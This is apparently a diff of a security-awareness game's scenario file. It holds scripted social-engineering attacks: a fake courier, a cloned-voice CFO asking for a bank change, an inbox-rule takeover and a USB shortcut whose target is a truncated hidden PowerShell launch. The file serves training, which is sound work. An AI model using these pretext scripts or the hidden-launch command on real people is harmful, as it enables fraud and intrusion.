-                "id": "tell",
-                "control": "chat.reply.send",
-                "arg": "thread:fleet",
-                "choiceKey": "a",
-                "label": "Paid it",
-                "lines": []
-              },
-              {
-                "id": "report",
-                "control": "sms.report",
-                "arg": "",
-                "choiceKey": "b",
-                "label": "Report",
-                "lines": []
-              },
-              {
-                "id": "block",
-                "control": "sms.block",
-                "arg": "",
-                "choiceKey": "b",
-                "label": "Block this sender",
-                "lines": []
-              }
-            ],
-            "choices": [
-              {
-                "key": "a",
-                "text": "Pay it in the Fleet app; tell the desk.",
-                "reaction": ""
-              },
-              {
-                "key": "b",
-                "text": "Report the text and block the toll agency.",
-                "reaction": ""
-              }
-            ]
-          }
-        ]
-      }
-    },
-    {
-      "eventId": "universal-courier-server-room",
-      "slot": "E",
-      "record": {
-        "id": "universal-courier-server-room",
-        "isAttack": true,
-        "difficulty": "medium",
-        "title": "The part for the server closet",
-        "debrief": "Tell: no ticket and no booked delivery behind a confident courier. Lever: helpfulness. Habit: deliveries stop at reception; check the visitor log and call IT on the directory number, not the slip. Real case: in 2026 the FBI warned that Silent Ransom Group sent people into offices to steal data.",
-        "family": "physical_pretext",
-        "familyLabel": "Physical access pretexts",
-        "setting": "{{now.weekday}}, 11:00. You are near the glass door to the lift landing.",
-        "message": "A courier at the glass door has a delivery for IT.",
-        "beats": [
-          {
-            "when": "11:00",
-            "host": "lobbyDoor",
-            "medium": "DOOR_VISITOR",
-            "trigger": "Door",
-            "notification": "Someone is at the glass door to the lift landing",
-            "artifact": {
-              "from": "",
-              "replyTo": "",
-              "subject": "Delivery for IT",
-              "body": "A courier holds up a box and a delivery slip.",
-              "finePrint": "",
-              "attachment": "Delivery slip",
-              "senderPhoneOrHandle": "555-0172",
-              "senderBadge": "",
-              "transcript": []
-            },
-            "npc": {
-              "name": "Marco Vela",
-              "jobTitle": "Courier, Birchstone Logistics",
-              "appearance": "Hi-vis vest, handheld scanner, a small box marked 'Network part – fragile'.",
-              "dialogue": [],
-              "participants": []
-            },
-            "supportingData": [
-              {
-                "key": "slip",
-                "label": "Delivery slip",
-                "value": "Birchstone Logistics · INC-48213 · Deliver to: server room · Contact 555-0172"
-              },
-              {
-                "key": "verify.1",
-                "label": "Visitor log",
-                "value": "No courier or IT delivery booked today."
-              },
-              {
-                "key": "verify.2",
-                "label": "IT ticket page",
-                "value": "No ticket INC-48213."
-              }
-            ],
-            "inspect": [
-              {
-                "field": "slip",
-                "find": "server room",
-                "note": "Deliveries go to reception, never past the door."
-              },
-              {
-                "field": "slip",
-                "find": "INC-48213",
-                "note": "Check the number on the IT ticket page."
-              }
-            ],
-            "records": [
-              {
-                "app": "browser",
-                "table": "bookmarks",
-                "id": "it-tickets",
-                "title": "IT tickets",
-                "status": "Company",
-                "fields": [
-                  {
-                    "key": "url",
-                    "value": "https://support.{{org.domain}}/"
-                  }
-                ]
-              }
-            ],
-            "contacts": [
-              {
-                "name": "Service Desk",
-                "number": "555-0100"
-              },
-              {
-                "name": "Reception",
-                "number": "555-0110"
-              }
-            ],
-            "dialogue": {
-              "start": "d1",
-              "nodes": [
-                {
-                  "id": "d1",
-                  "speaker": "Marco",
-                  "text": "Hi! Delivery for IT, a replacement network part. Ticket INC-48213. They said drop it in the server room.",
-                  "replies": [
-                    {
-                      "text": "Let's take it down to reception.",
-                      "action": "walk"
-                    },
-                    {
-                      "text": "Which ticket was that again?",
-                      "next": "d2"
-                    },
-                    {
-                      "text": "Sure, come through. It's on the left.",
-                      "action": "hold"
-                    }
-                  ]
-                },
-                {
-                  "id": "d2",
-                  "speaker": "Marco",
-                  "text": "INC-48213. I've got two more drops, so if you could badge me in, I'll be two minutes.",
-                  "replies": [
-                    {
-                      "text": "I'll ring the number on your slip.",
-                      "action": "dial-slip"
-                    },
-                    {
-                      "text": "OK, follow me.",
-                      "action": "hold"
-                    },
-                    {
-                      "text": "Let's go down to reception.",
-                      "action": "walk"
-                    }
-                  ]
-                }
-              ]
-            },
-            "verify": [],
-            "actions": [
-              {
-                "id": "hold",
-                "control": "world.door.hold",
-                "arg": "",
-                "choiceKey": "a",
-                "label": "Hold the door open",
-                "lines": [
-                  "Marco: Cheers! Server room's this way, yeah?"
-                ]
-              },
-              {
-                "id": "walk",
-                "control": "world.walk.reception",
-                "arg": "",
-                "choiceKey": "b",
-                "label": "Go to reception",
-                "lines": [
-                  "Marco: Fine, but I've got two more drops."
-                ]
-              },
-              {
-                "id": "shut",
-                "control": "world.door.close",
-                "arg": "",
-                "choiceKey": "b",
-                "label": "Shut the door",
-                "lines": []
-              },
-              {
-                "id": "dial-slip",
-                "control": "phone.dial",
-                "arg": "5550172",
-                "choiceKey": "c",
-                "label": "Call 555-0172",
-                "lines": [
-                  "Dispatch: Yep, that's our driver. Just let him up, thanks."
-                ]
-              }
-            ],
-            "choices": [
-              {
-                "key": "a",
-                "text": "Hold the door and show the courier to the server closet.",
-                "reaction": ""
-              },
-              {
-                "key": "b",
-                "text": "Keep the door shut and walk them to reception.",
-                "reaction": ""
-              },
-              {
-                "key": "c",
-                "text": "Call the contact number on the delivery slip.",
-                "reaction": "Ringing…"
               }
             ]
           },
           {
-            "when": "+3m",
-            "host": "npc.approach",
-            "medium": "NPC_DIALOGUE",
-            "trigger": "Meeting",
-            "notification": "Marco catches up with you at reception",
-            "artifact": {
-              "from": "",
-              "replyTo": "",
-              "subject": "At reception",
-              "body": "Reception is busy with a visitor. Marco holds the box out to you.",
-              "finePrint": "",
-              "attachment": "",
-              "senderPhoneOrHandle": "",
-              "senderBadge": "",
-              "transcript": []
-            },
-            "npc": {
-              "name": "Marco Vela",
-              "jobTitle": "Courier, Birchstone Logistics",
-              "appearance": "Hi-vis vest, handheld scanner, a small box marked 'Network part – fragile'.",
-              "dialogue": [],
-              "participants": []
-            },
-            "supportingData": [
-              {
-                "key": "verify.1",
-                "label": "Visitor log",
-                "value": "No courier or IT delivery booked today."
-              },
-              {
-                "key": "verify.2",
-                "label": "Service desk, 555-0100",
-                "value": "No ticket INC-48213 and no part on order."
-              }
-            ],
-            "inspect": [
-              {
-                "field": "body",
-                "find": "box",
-                "note": "No ticket, no booking, and still it must reach the server closet."
-              }
-            ],
-            "records": [],
-            "contacts": [
-              {
-                "name": "Service Desk",
-                "number": "555-0100"
-              }
-            ],
-            "dialogue": {
-              "start": "r1",
-              "nodes": [
-                {
-                  "id": "r1",
-                  "speaker": "Marco",
-                  "text": "It has to be in the server room by twelve or their outage drags on. Can you sign and take it up?",
-                  "replies": [
-                    {
-                      "text": "Fine, I'll take it up myself.",
-                      "action": "carry"
-                    },
-                    {
-                      "text": "Reception will hold it for IT.",
-                      "action": "leave"
-                    },
-                    {
-                      "text": "I'll sign, and IT can collect it from me.",
-                      "action": "sign"
-                    }
-                  ]
-                }
-              ]
-            },
-            "verify": [
-              {
-                "who": "it",
-                "says": "We haven't ordered anything. Please keep the box at reception."
-              }
-            ],
-            "actions": [
-              {
-                "id": "leave",
-                "control": "world.parcel.leaveReception",
-                "arg": "",
-                "choiceKey": "a",
-                "label": "Leave at reception",
-                "lines": []
-              },
-              {
-                "id": "back",
-                "control": "world.walk.away",
-                "arg": "",
-                "choiceKey": "a",
-                "label": "Head back upstairs",
-                "lines": []
-              },
-              {
-                "id": "carry",
-                "control": "world.parcel.carryIt",
-                "arg": "",
-                "choiceKey": "b",
-                "label": "Carry it upstairs myself",
-                "lines": []
-              },
-              {
-                "id": "sign",
-                "control": "world.parcel.sign",
-                "arg": "",
-                "choiceKey": "c",
-                "label": "Sign and keep it for IT",
-                "lines": []
-              }
-            ],
-            "choices": [
-              {
-                "key": "a",
-                "text": "Leave it at reception and head back up.",
-                "reaction": ""
-              },
-              {
-                "key": "b",
-                "text": "Carry the parcel up to the server closet myself.",
-                "reaction": ""
-              },
-              {
-                "key": "c",
-                "text": "Sign for it and keep it at my desk for IT.",
-                "reaction": ""
-              }
-            ],
-            "condition": "beat1 == b"
-          }
-        ]
-      }
-    },
-    {
-      "eventId": "finance-cfo-voice-escrow",
-      "slot": "C",
-      "record": {
-        "id": "finance-cfo-voice-escrow",
-        "isAttack": true,
-        "difficulty": "high",
-        "title": "The escrow agent changed banks",
-        "debrief": "Tell: none on the call; voice and caller ID were faked. Lever: authority. Habit: confirm any bank change by calling back on the directory number. Real case: Arup lost $25 million after a deepfake video call with its 'CFO' (2024); the FBI warns of AI voice cloning (2024).",
-        "family": "deepfake",
-        "familyLabel": "Deepfake voice and video",
-        "setting": "{{now.weekday}}, 11:15. You own the payment queue today.",
-        "message": "The CFO calls about a payment that's already approved.",
-        "beats": [
-          {
-            "when": "11:15",
-            "host": "deskPhone",
-            "medium": "PHONE_CALL",
-            "trigger": "Phone",
-            "notification": "Incoming call: {{people.cfo.full_name}}",
-            "artifact": {
-              "from": "{{people.cfo.full_name}}",
-              "replyTo": "",
-              "subject": "",
-              "body": "",
-              "finePrint": "",
-              "attachment": "",
-              "senderPhoneOrHandle": "{{people.cfo.phone}}",
-              "senderBadge": "",
-              "transcript": []
-            },
-            "npc": {
-              "name": "{{people.cfo.full_name}}",
-              "jobTitle": "CFO (as heard)",
-              "appearance": "Voice only. Sounds exactly like {{people.cfo.first_name}}.",
-              "dialogue": [],
-              "participants": []
-            },
-            "supportingData": [
-              {
-                "key": "caller",
-                "label": "Caller ID",
-                "value": "{{people.cfo.full_name}} · {{people.cfo.phone}}"
-              },
-              {
-                "key": "verify.1",
-                "label": "Deal room: PAY-7744",
-                "value": "No bank-change letter from the escrow agent in the deal room."
-              },
-              {
-                "key": "verify.2",
-                "label": "{{people.cfo.first_name}}'s directory line, {{people.cfo.phone}} (you dial)",
-                "value": "{{people.cfo.first_name}}: I haven't called you today. Don't change anything."
-              }
-            ],
-            "inspect": [],
-            "records": [
-              {
-                "app": "work",
-                "table": "payments",
-                "id": "PAY-7744",
-                "title": "Acquisition escrow",
-                "status": "Approved",
-                "fields": [
-                  {
-                    "key": "amount",
-                    "value": "$186,000"
-                  },
-                  {
-                    "key": "beneficiary",
-                    "value": "Escrow agent, account ending 2291"
-                  }
-                ],
-                "actions": [
-                  {
-                    "key": "changeBeneficiary",
-                    "value": "Update beneficiary"
-                  },
-                  {
-                    "key": "hold",
-                    "value": "Hold PAY-7744"
-                  },
-                  {
-                    "key": "cancel",
-                    "value": "Cancel PAY-7744"
-                  },
-                  {
-                    "key": "requestSecondApproval",
-                    "value": "Send for approval"
-                  },
-                  {
-                    "key": "releaseNow",
-                    "value": "Release it now myself"
-                  }
-                ]
-              },
-              {
-                "app": "work",
-                "table": "documents",
-                "id": "deal-room",
-                "title": "Deal room: acquisition closing",
-                "status": "Open",
-                "fields": [
-                  {
-                    "key": "latest upload",
-                    "value": "No bank-change letter"
-                  }
-                ]
-              }
-            ],
-            "contacts": [
-              {
-                "name": "{{people.cfo.full_name}}",
-                "number": "{{people.cfo.phone}}"
-              }
-            ],
-            "dialogue": {
-              "start": "v1",
-              "nodes": [
-                {
-                  "id": "v1",
-                  "speaker": "{{people.cfo.first_name}} (as heard)",
-                  "text": "{{player.first_name}}, it's {{people.cfo.first_name}}. I'm about to board. The escrow agent on PAY-7744 changed banks; can you update the beneficiary?",
-                  "replies": [
-                    {
-                      "text": "Which bank are they moving to?",
-                      "next": "v2"
-                    },
-                    {
-                      "text": "Sure, send me the new details.",
-                      "next": "v3"
-                    },
-                    {
-                      "text": "I'll check with you on your directory line.",
-                      "next": "v4"
-                    }
-                  ]
-                },
-                {
-                  "id": "v2",
-                  "speaker": "{{people.cfo.first_name}} (as heard)",
-                  "text": "Northbay Trust, account ending 6610. The letter's in the deal room. It has to settle by three or the closing slips.",
-                  "replies": [
-                    {
-                      "text": "OK, updating PAY-7744 now.",
-                      "action": "update"
-                    },
-                    {
-                      "text": "I'll hold it until I confirm.",
-                      "action": "hold"
-                    },
-                    {
-                      "text": "What number can I reach you on?",
-                      "next": "v4"
-                    }
-                  ]
-                },
-                {
-                  "id": "v3",
-                  "speaker": "{{people.cfo.first_name}} (as heard)",
-                  "text": "Northbay Trust, account ending 6610. Can you do it while I'm on the line?",
-                  "replies": [
-                    {
-                      "text": "I'll hold it and call you back.",
-                      "action": "hold"
-                    },
-                    {
-                      "text": "Give me a number to call you back on.",
-                      "next": "v4"
-                    },
-                    {
-                      "text": "Done in a minute.",
-                      "action": "update"
-                    }
-                  ]
-                },
-                {
-                  "id": "v4",
-                  "speaker": "{{people.cfo.first_name}} (as heard)",
-                  "text": "I'm heading to the gate. Call or message me if you need to, but it has to settle by three.",
-                  "replies": [
-                    {
-                      "text": "I'll call your usual number.",
-                      "action": "hangup"
-                    },
-                    {
-                      "text": "I'll hold it for now.",
-                      "action": "hold"
-                    },
-                    {
-                      "text": "I'll update it for you then.",
-                      "action": "update"
-                    }
-                  ]
-                },
-                {
-                  "id": "bye",
-                  "speaker": "{{people.cfo.first_name}} (as heard)",
-                  "text": "Thanks. Speak in a second.",
-                  "replies": []
-                }
-              ]
-            },
-            "verify": [
-              {
-                "who": "cfo",
-                "says": "That wasn't me. Keep PAY-7744 on hold and report it."
-              }
-            ],
-            "actions": [
-              {
-                "id": "update",
-                "control": "work.action",
-                "arg": "PAY-7744.changeBeneficiary",
-                "choiceKey": "a",
-                "label": "Update beneficiary",
-                "lines": []
-              },
-              {
-                "id": "hold",
-                "control": "work.action",
-                "arg": "PAY-7744.hold",
-                "choiceKey": "b",
-                "label": "Hold PAY-7744",
-                "lines": []
-              },
-              {
-                "id": "hangup",
-                "control": "phone.hangup",
-                "arg": "",
-                "choiceKey": "b",
-                "label": "Hang up",
-                "lines": []
-              },
-              {
-                "id": "ask-ap",
-                "control": "chat.reply.send",
-                "arg": "thread:ap-team",
-                "choiceKey": "c",
-                "label": "Can someone second-approve PAY-7744?",
-                "lines": []
-              }
-            ],
-            "choices": [
-              {
-                "key": "a",
-                "text": "Update the beneficiary on PAY-7744 while the CFO waits.",
-                "reaction": ""
-              },
-              {
-                "key": "b",
-                "text": "Hold PAY-7744 and hang up to call the CFO back.",
-                "reaction": ""
-              },
-              {
-                "key": "c",
-                "text": "Ask an AP colleague to second-approve the change.",
-                "reaction": ""
-              }
-            ]
-          }
-        ]
-      }
-    },
-    {
-      "eventId": "universal-calendar-invite-lure-twin",
-      "slot": null,
-      "record": {
-        "id": "universal-calendar-invite-lure-twin",
-        "isAttack": false,
-        "difficulty": "medium",
-        "title": "The briefing in five minutes",
-        "debrief": "Real: a {{org.domain}} organizer, a meet.{{org.domain}} link, and the briefing in HR's calendar. Habit: check the organizer, then join, as you did.",
-        "family": "credential_phishing",
-        "familyLabel": "Legitimate look-alike",
-        "setting": "{{now.weekday}}, 11:30. You're between tasks.",
-        "message": "A confidential briefing about your team appears in your calendar.",
-        "beats": [
-          {
-            "when": "11:30",
-            "host": "pc.mail",
-            "medium": "PC_EMAIL",
-            "trigger": "Computer",
-            "notification": "Invitation: Team changes briefing (confidential), 11:35",
-            "artifact": {
-              "from": "{{people.hr_partner.full_name}}",
-              "replyTo": "",
-              "subject": "Team changes briefing (confidential)",
-              "body": "Short briefing on changes to your team before the wider announcement. Please read the pack before we start.\n\n[Open briefing pack]   [Accept]   [Decline]",
-              "finePrint": "",
-              "attachment": "",
-              "senderPhoneOrHandle": "",
-              "senderBadge": "",
-              "transcript": []
-            },
-            "npc": {
-              "name": "",
-              "jobTitle": "",
-              "appearance": "",
-              "dialogue": [],
-              "participants": []
-            },
-            "supportingData": [
-              {
-                "key": "invite.start",
-                "label": "Start",
-                "value": "11:35"
-              },
-              {
-                "key": "invite.end",
-                "label": "End",
-                "value": "11:55"
-              },
-              {
-                "key": "invite.organizer",
-                "label": "Organizer",
-                "value": "{{people.hr_partner.email_local}}@{{org.domain}}"
-              },
-              {
-                "key": "invite.joinUrl",
-                "label": "Pack and join link",
-                "value": "https://meet.{{org.domain}}/team-briefing"
-              },
-              {
-                "key": "verify.1",
-                "label": "Your calendar and HR's",
-                "value": "11:35 · Team changes briefing, HR."
-              },
-              {
-                "key": "verify.2",
-                "label": "Chat with {{people.hr_partner.first_name}}",
-                "value": "{{people.hr_partner.first_name}}: Yes, join at 2, it's short."
-              }
-            ],
-            "inspect": [
-              {
-                "field": "invite.organizer",
-                "find": "{{org.domain}}",
-                "note": "The company's own domain."
-              }
-            ],
-            "records": [],
-            "contacts": [],
-            "verify": [
-              {
-                "who": "it",
-                "says": "That's HR's invite. Join it."
-              }
-            ],
-            "actions": [
-              {
-                "id": "join",
-                "control": "calendar.join",
-                "arg": "",
-                "choiceKey": "a",
-                "label": "Join",
-                "lines": []
-              },
-              {
-                "id": "tell-hr",
-                "control": "chat.reply.send",
-                "arg": "thread:hr",
-                "choiceKey": "a",
-                "label": "Joining now",
-                "lines": []
-              },
-              {
-                "id": "report",
-                "control": "calendar.report",
-                "arg": "",
-                "choiceKey": "b",
-                "label": "Report to IT",
-                "lines": []
-              }
-            ],
-            "choices": [
-              {
-                "key": "a",
-                "text": "Join and tell HR you're on.",
-                "reaction": ""
-              },
-              {
-                "key": "b",
-                "text": "Report the invite to IT to be safe.",
-                "reaction": ""
-              }
-            ]
-          }
-        ]
-      }
-    },
-    {
-      "eventId": "finance-admin-pc-alert",
-      "slot": "F",
-      "record": {
-        "id": "finance-admin-pc-alert",
-        "isAttack": true,
-        "difficulty": "high",
-        "title": "The rule you didn't make",
-        "debrief": "Tell: a mail rule or a file you didn't create, after an earlier slip. Lever: habit. Habit: turn off what you didn't set up and tell the service desk. Real case: attackers hide replies with inbox rules (MITRE T1564.008); Huntress found such rules behind vendor invoice fraud.",
-        "family": "account_takeover",
-        "familyLabel": "Account takeover follow-up",
-        "setting": "{{now.weekday}}, 11:40. You are back at your desk before lunch.",
-        "message": "A notice pops up on your PC.",
-        "beats": [
-          {
-            "when": "11:40",
-            "host": "pc.mail",
-            "medium": "PC_EMAIL",
-            "trigger": "Computer",
-            "notification": "Mail — A new inbox rule was added to your mailbox",
-            "artifact": {
-              "from": "{{org.name}} Mail",
-              "replyTo": "",
-              "subject": "A new inbox rule was added to your mailbox",
-              "body": "A rule named \"Statements\" was added to your mailbox.\n\nIt moves messages from *@vendor-primary.example.com to Statements.\n\n[View rule]   [Keep rule]   [Turn off rule]",
-              "finePrint": "",
-              "attachment": "",
-              "senderPhoneOrHandle": "",
-              "senderBadge": "",
-              "transcript": []
-            },
-            "npc": {
-              "name": "",
-              "jobTitle": "",
-              "appearance": "",
-              "dialogue": [],
-              "participants": []
-            },
-            "supportingData": [
-              {
-                "key": "rule.created",
-                "label": "Rule details: created by",
-                "value": "You, 10:02, from a mobile browser"
-              },
-              {
-                "key": "verify.1",
-                "label": "IT announcements (bookmark)",
-                "value": "No mailbox changes announced this week."
-              },
-              {
-                "key": "verify.2",
-                "label": "Service desk, 555-0100 (you dial)",
-                "value": "We see a sign-in with your password from a home line at 10:01. That rule isn't ours."
-              }
-            ],
-            "inspect": [
-              {
-                "field": "rule.created",
-                "find": "You, 10:02",
-                "note": "You didn't make it; you were matching payments at 10:02."
-              }
-            ],
-            "records": [
-              {
-                "app": "work",
-                "table": "mail_rules",
-                "id": "rule-stmt",
-                "title": "Statements",
-                "status": "On",
-                "fields": [
-                  {
-                    "key": "moves",
-                    "value": "*@vendor-primary.example.com to Statements"
-                  }
-                ],
-                "actions": [
-                  {
-                    "key": "keep",
-                    "value": "Keep the rule on"
-                  },
-                  {
-                    "key": "turnOff",
-                    "value": "Turn off the rule"
-                  },
-                  {
-                    "key": "delete",
-                    "value": "Delete rule myself"
-                  }
-                ]
-              },
-              {
-                "app": "browser",
-                "table": "bookmarks",
-                "id": "it-announcements",
-                "title": "IT announcements",
-                "status": "Company",
-                "fields": [
-                  {
-                    "key": "url",
-                    "value": "https://support.{{org.domain}}/news"
-                  }
-                ]
-              },
-              {
-                "app": "work",
-                "table": "notices",
-                "id": "rule-notice",
-                "title": "New inbox rule notice",
-                "status": "Unread",
-                "fields": [],
-                "actions": [
-                  {
-                    "key": "acknowledge",
-                    "value": "Acknowledge"
-                  }
-                ]
-              }
-            ],
-            "contacts": [
-              {
-                "name": "Service Desk",
-                "number": "555-0100"
-              }
-            ],
-            "verify": [
-              {
-                "who": "it",
-                "says": "Not ours. Leave it off; we're resetting your sessions."
-              }
-            ],
-            "actions": [
-              {
-                "id": "keep",
-                "control": "work.action",
-                "arg": "rule-stmt.keep",
-                "choiceKey": "a",
-                "label": "Keep the rule on",
-                "lines": []
-              },
-              {
-                "id": "off",
-                "control": "work.action",
-                "arg": "rule-stmt.turnOff",
-                "choiceKey": "b",
-                "label": "Turn off the rule",
-                "lines": []
-              },
-              {
-                "id": "tell-desk",
-                "control": "chat.reply.send",
-                "arg": "thread:service-desk",
-                "choiceKey": "b",
-                "label": "Tell service desk",
-                "lines": []
-              },
-              {
-                "id": "delete",
-                "control": "work.action",
-                "arg": "rule-stmt.delete",
-                "choiceKey": "c",
-                "label": "Delete rule myself",
-                "lines": []
-              }
-            ],
-            "choices": [
-              {
-                "key": "a",
-                "text": "Keep the rule; IT probably set it up for you.",
-                "reaction": ""
-              },
-              {
-                "key": "b",
-                "text": "Turn it off and tell the service desk.",
-                "reaction": ""
-              },
-              {
-                "key": "c",
-                "text": "Delete the rule and carry on with the payments.",
-                "reaction": ""
-              }
-            ],
-            "condition": "l1.A4 == a"
-          },
-          {
-            "when": "11:40",
+            "when": "09:35",
             "host": "pc.files",
             "medium": "PC_FILES",
             "trigger": "Computer",
-            "notification": "{{org.name}} Endpoint Protection — 1 item from drive E: was quarantined",
+            "notification": "USB drive (E:) · HR_PAYROLL_Q4",
+            "condition": "beat1 == a",
             "artifact": {
               "from": "",
               "replyTo": "",
-              "subject": "Drive E: (Salary review)",
-              "body": "The drive you plugged in earlier is still connected. A new file has appeared next to the salary sheet.",
+              "subject": "Drive E: (HR_PAYROLL_Q4)",
+              "body": "Drive from unknown manufacturer · Volume label: HR_PAYROLL_Q4 · Last modified: Today 6:14 AM",
               "finePrint": "",
               "attachment": "",
               "senderPhoneOrHandle": "",
@@ -2644,134 +1196,245 @@
               "dialogue": [],
               "participants": []
             },
-            "supportingData": [
-              {
-                "key": "file.type",
-                "label": "Type",
-                "value": "Shortcut (.lnk), 2 KB"
-              },
-              {
-                "key": "file.target",
-                "label": "Target",
-                "value": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe -w hidden …"
-              },
-              {
-                "key": "verify.1",
-                "label": "{{org.name}} protection history",
-                "value": "Quarantined: update.vbs from E:, 10:31. One process still active."
-              },
-              {
-                "key": "verify.2",
-                "label": "Service desk, 555-0100 (you dial)",
-                "value": "We see your PC calling out since 10:31. Leave it on; we're isolating it."
-              }
-            ],
-            "inspect": [
-              {
-                "field": "file.type",
-                "find": "Shortcut",
-                "note": "Not a PDF: a shortcut that runs a program."
-              }
-            ],
-            "records": [],
-            "contacts": [
-              {
-                "name": "Service Desk",
-                "number": "555-0100"
-              }
-            ],
             "files": [
               {
-                "name": "Salary review.xlsx",
-                "size": "18 KB",
+                "name": "Salary Review 2025 - final.xlsx",
+                "size": "4.2 MB",
                 "folder": "E:/",
                 "kind": "file"
               },
               {
-                "name": "Salary review (safe copy).pdf.lnk",
-                "size": "2 KB",
+                "name": "Teams meeting notes - Q4 planning.docx",
+                "size": "1.7 MB",
+                "folder": "E:/",
+                "kind": "file"
+              },
+              {
+                "name": "HR contact list.pdf.lnk",
+                "size": "8 KB",
                 "folder": "E:/",
                 "kind": "shortcut"
+              },
+              {
+                "name": "README - payroll export.txt",
+                "size": "3 KB",
+                "folder": "E:/",
+                "kind": "file"
               }
             ],
-            "verify": [],
+            "supportingData": [
+              {
+                "key": "file.drive",
+                "label": "Drive",
+                "value": "Drive from unknown manufacturer · Volume label: HR_PAYROLL_Q4 · Last modified: Today 6:14 AM"
+              }
+            ],
+            "inspect": [
+              {
+                "field": "file.drive"
+              }
+            ],
             "actions": [
               {
-                "id": "eject",
+                "id": "files-open-0",
+                "control": "files.open",
+                "arg": "Salary Review 2025 - final.xlsx",
+                "choiceKey": "a",
+                "label": "Open Salary Review 2025 - final.xlsx",
+                "lines": []
+              },
+              {
+                "id": "files-open-1",
+                "control": "files.open",
+                "arg": "Teams meeting notes - Q4 planning.docx",
+                "choiceKey": "a",
+                "label": "Open Teams meeting notes - Q4 planning.docx",
+                "lines": []
+              },
+              {
+                "id": "files-open-2",
+                "control": "files.open",
+                "arg": "HR contact list.pdf.lnk",
+                "choiceKey": "a",
+                "label": "Open HR contact list.pdf.lnk",
+                "lines": []
+              },
+              {
+                "id": "files-open-3",
+                "control": "files.open",
+                "arg": "README - payroll export.txt",
+                "choiceKey": "c",
+                "label": "Open README - payroll export.txt",
+                "lines": []
+              },
+              {
+                "id": "files-eject-4",
                 "control": "files.eject",
                 "arg": "",
-                "choiceKey": "a",
-                "label": "Eject drive",
-                "lines": []
-              },
-              {
-                "id": "report-file",
-                "control": "files.report",
-                "arg": "Salary review (safe copy).pdf.lnk",
-                "choiceKey": "a",
-                "label": "Report file",
-                "lines": []
-              },
-              {
-                "id": "open",
-                "control": "files.open",
-                "arg": "Salary review (safe copy).pdf.lnk",
                 "choiceKey": "b",
-                "label": "Open safe copy",
+                "label": "⏏ Eject Drive Without Opening",
                 "lines": []
               },
               {
-                "id": "delete",
-                "control": "files.delete",
-                "arg": "Salary review (safe copy).pdf.lnk",
-                "choiceKey": "c",
-                "label": "Delete file",
+                "id": "files-report-5",
+                "control": "files.report",
+                "arg": "",
+                "choiceKey": "b",
+                "label": "📋 Report to IT",
                 "lines": []
               }
             ],
             "choices": [
               {
                 "key": "a",
-                "text": "Eject the drive and report the file.",
-                "reaction": ""
-              },
-              {
-                "key": "b",
-                "text": "Open the 'safe copy' to see the salary file.",
+                "text": "Open Salary Review 2025 - final.xlsx / Open Teams meeting notes - Q4 planning.docx / Open HR contact list.pdf.lnk",
                 "reaction": ""
               },
               {
                 "key": "c",
-                "text": "Delete the new file and carry on.",
+                "text": "Open README - payroll export.txt",
+                "reaction": ""
+              },
+              {
+                "key": "b",
+                "text": "⏏ Eject Drive Without Opening / 📋 Report to IT",
                 "reaction": ""
               }
-            ],
-            "condition": "l1.D == a && l1.A4 != a"
+            ]
           }
-        ]
-      },
-      "otherwise": {
-        "id": "finance-admin-pc-alert-twin",
-        "isAttack": false,
-        "difficulty": "high",
-        "title": "The rule IT made",
-        "debrief": "Real: the rule was created by the Service Desk under CHG-1192, which the IT page announced. Habit: check where a change came from, then keep it, as you did.",
-        "family": "account_takeover",
-        "familyLabel": "Legitimate look-alike",
-        "setting": "{{now.weekday}}, 11:40. You are back at your desk before lunch.",
-        "message": "A notice pops up on your PC.",
+        ],
+        "gradeAllBeats": true
+      }
+    },
+    {
+      "eventId": "l1main-courier-door",
+      "slot": "E",
+      "record": {
+        "id": "l1main-courier-door",
+        "isAttack": true,
+        "difficulty": "medium",
+        "title": "Courier at the door",
+        "family": "physical_pretext",
+        "familyLabel": "Physical access pretexts",
+        "debrief": "An unverified visitor asking for the server room is the attack. The DHL uniform was purchased online for £40. The 'compatibility check' was cover for installing a network tap. Legitimate couriers deliver to reception; they never need access to server rooms or network equipment. Always verify with reception/security before allowing access to sensitive areas.",
+        "setting": "Unexpected delivery. The courier has an unusual request after you sign. What do you do?",
+        "message": "Unexpected delivery. The courier has an unusual request after you sign. What do you do?",
         "beats": [
           {
-            "when": "11:40",
-            "host": "pc.mail",
-            "medium": "PC_EMAIL",
-            "trigger": "Computer",
-            "notification": "Mail — A new inbox rule was added to your mailbox",
+            "when": "09:41",
+            "host": "lobbyDoor",
+            "medium": "DOOR_VISITOR",
+            "trigger": "Door",
+            "notification": "Delivery for this address",
             "artifact": {
-              "from": "{{org.name}} Mail",
+              "from": "",
               "replyTo": "",
-              "subject": "A new inbox rule was added to your mailbox",
-              "body": "A rule named \"Statements\" was added to your mailbox.\n\nIt moves messages from *@vendor-primary.example.com to Statements.\n\n[View rule]   [Keep rule]   [Turn off rule]",
+              "subject": "Delivery for this address",
+              "body": "DHL Express Delivery · Server Components — Handle with care",
+              "finePrint": "",
+              "attachment": "",
+              "senderPhoneOrHandle": "",
+              "senderBadge": "",
+              "transcript": []
+            },
+            "npc": {
+              "name": "Courier",
+              "jobTitle": "DHL Express",
+              "appearance": "",
+              "dialogue": [],
+              "participants": []
+            },
+            "dialogue": {
+              "start": "c1",
+              "nodes": [
+                {
+                  "id": "c1",
+                  "speaker": "Courier",
+                  "text": "DHL Express, delivery for the office. I have a package for your IT department.",
+                  "replies": [
+                    {
+                      "text": "Sign for Delivery",
+                      "next": "c2"
+                    }
+                  ]
+                },
+                {
+                  "id": "c2",
+                  "speaker": "Courier",
+                  "text": "Thanks. Also — I need to quickly check a few network ports in your server room to confirm this hardware will be compatible. Only takes 2 minutes.",
+                  "replies": [
+                    {
+                      "text": "Sure, come in →",
+                      "action": "world-door-hold-0"
+                    },
+                    {
+                      "text": "Wait here, I'll get security",
+                      "action": "world-walk-reception-1"
+                    }
+                  ]
+                }
+              ]
+            },
+            "actions": [
+              {
+                "id": "world-door-hold-0",
+                "control": "world.door.hold",
+                "arg": "",
+                "choiceKey": "a",
+                "label": "Sure, come in →",
+                "lines": []
+              },
+              {
+                "id": "world-walk-reception-1",
+                "control": "world.walk.reception",
+                "arg": "",
+                "choiceKey": "b",
+                "label": "Wait here, I'll get security",
+                "lines": []
+              }
+            ],
+            "choices": [
+              {
+                "key": "a",
+                "text": "Sure, come in →",
+                "reaction": ""
+              },
+              {
+                "key": "b",
+                "text": "Wait here, I'll get security",
+                "reaction": ""
+              }
+            ]
+          }
+        ],
+        "gradeAllBeats": false
+      }
+    },
+    {
+      "eventId": "l1main-admin-process",
+      "slot": "F",
+      "record": {
+        "id": "l1main-admin-process",
+        "isAttack": true,
+        "difficulty": "high",
